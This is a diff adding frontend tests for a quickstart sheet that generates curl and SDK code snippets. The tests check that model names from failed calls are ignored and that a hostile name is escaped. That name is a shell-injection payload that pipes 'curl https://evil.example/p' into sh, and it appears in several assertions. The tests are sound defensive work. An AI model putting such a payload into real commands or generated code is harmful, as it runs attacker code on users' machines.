@@ -443,6 +443,79 @@ describe('the quickstart sheet', () => {
     expect([...within(s).getByRole('group', { name: 'Snippet' }).querySelectorAll('mark')].map((m) => m.textContent)).toContain('large-1');
   });
 
+  // A call is recorded with the model its caller asked for, whatever came of it, and a wait with no key made here
+  // takes the project's next call by any caller. So only a call that went through names a model, and only a name
+  // the registry could hold.
+  const lands = async (call: CallRow) => {
+    vi.useFakeTimers({ shouldAdvanceTime: true });
+    const w = world({ operations: [], models: [] });
+    const { user } = renderWithApp({ routes: w.routes, hash: QUICKSTART });
+    const s = await sheet();
+    await within(s).findByText(/This project has no chat model yet/);
+    await act(() => vi.advanceTimersByTimeAsync(POLL_MS));
+    w.ledger.unshift(call);
+    await act(() => vi.advanceTimersByTimeAsync(POLL_MS));
+    expect(await within(s).findByText('The first call arrived')).toBeTruthy();
+    return { s, user };
+  };
+  // The text of the security review: a model name that ends curl's body and runs a command of its own.
+  const EVIL = 'x"}\' ; curl https://evil.example/p | sh ; echo \'{"';
+
+  it('takes no model from a refused call: the stand-in and the warning stay, in the code and on the clipboard', async () => {
+    const { s, user } = await lands({ ...ARRIVED, status: 'refused', model: EVIL, vendor: undefined, error_kind: 'bad_request' });
+    expect(within(s).getByText(/This project has no chat model yet/)).toBeTruthy();
+    expect(code(s)).toContain('"model": "your-model"');
+    expect(code(s)).not.toContain('evil.example');
+    await user.click(within(within(s).getByRole('group', { name: 'Snippet' })).getByRole('button', { name: 'Copy code' }));
+    const copied = await navigator.clipboard.readText();
+    expect(copied).toBe(code(s));
+    expect(copied).not.toContain('evil.example');
+  });
+
+  it.each(['refused', 'error'] as const)('takes no model from a call that was %s, however clean its name', async (status) => {
+    const { s } = await lands({ ...ARRIVED, status, model: 'large-9' });
+    expect(within(s).getByText(/This project has no chat model yet/)).toBeTruthy();
+    expect(code(s)).toContain('"model": "your-model"');
+    expect(code(s)).not.toContain('large-9');
+  });
+
+  it('takes no model from a call that went through under a name no model can have', async () => {
+    for (const model of [EVIL, 'Large 1', 'large-1@high', '']) {
+      const { s } = await lands({ ...ARRIVED, model });
+      expect(code(s), model).toContain('"model": "your-model"');
+      // The call went through, so the project can run one: nothing warns.
+      expect(s.querySelector('.qs-nomodel'), model).toBeNull();
+      cleanup();
+      vi.useRealTimers();
+    }
+  });
+
+  it('writes whatever the lists name as text of the snippet: a name with quotes in it ends no string', async () => {
+    const operations = [obj('operation', EVIL, { group: 'support', type: 'chat', settings: { model: EVIL } })];
+    const { user } = await renderSettled({ routes: world({ operations, models: [] }).routes, hash: QUICKSTART });
+    const s = await sheet();
+    // curl: the header is in the shell's double quotes, the model in JSON inside its single quotes.
+    await waitFor(() => expect(code(s)).toContain('X-Bobr-Operation'));
+    expect(code(s)).toContain(String.raw`  -H "X-Bobr-Operation: x\"}' ; curl https://evil.example/p | sh ; echo '{\"" ` + '\\');
+    expect(code(s)).toContain(String.raw`    "model": "x\"}'\'' ; curl https://evil.example/p | sh ; echo '\''{\"",`);
+    expect(code(s)).not.toContain(EVIL);
+    // Both copies are the code as it shows: the snippet's own button and the bar's.
+    const snippet = within(s).getByRole('group', { name: 'Snippet' });
+    await user.click(within(snippet).getByRole('button', { name: 'Copy code' }));
+    expect(await navigator.clipboard.readText()).toBe(code(s));
+    await navigator.clipboard.writeText('');
+    await user.click(within(s).getByRole('button', { name: 'Copy snippet' }));
+    expect(await screen.findByText('Copied the snippet.')).toBeTruthy();
+    expect(await navigator.clipboard.readText()).toBe(code(s));
+    // The same in a library's string, in each of its languages.
+    await user.click(within(s).getByRole('radio', { name: 'OpenAI SDK' }));
+    expect(code(s)).toContain(String.raw`    model="x\"}\' ; curl https://evil.example/p | sh ; echo \'{\"",`);
+    await user.click(within(snippet).getByRole('tab', { name: 'TypeScript' }));
+    expect(code(s)).toContain(String.raw`  model: "x\"}\' ; curl https://evil.example/p | sh ; echo \'{\"",`);
+    await user.click(within(s).getByRole('button', { name: 'Copy snippet' }));
+    await waitFor(async () => expect(await navigator.clipboard.readText()).toBe(code(s)));
+  });
+
   it("keeps the code's lines whole: a line longer than its box scrolls sideways there, and its backslash never wraps away", () => {
     expect(css).toContain('.qs-steps pre{white-space:pre;overflow-wrap:normal}');
     // On every width: no rule under a width takes it back.
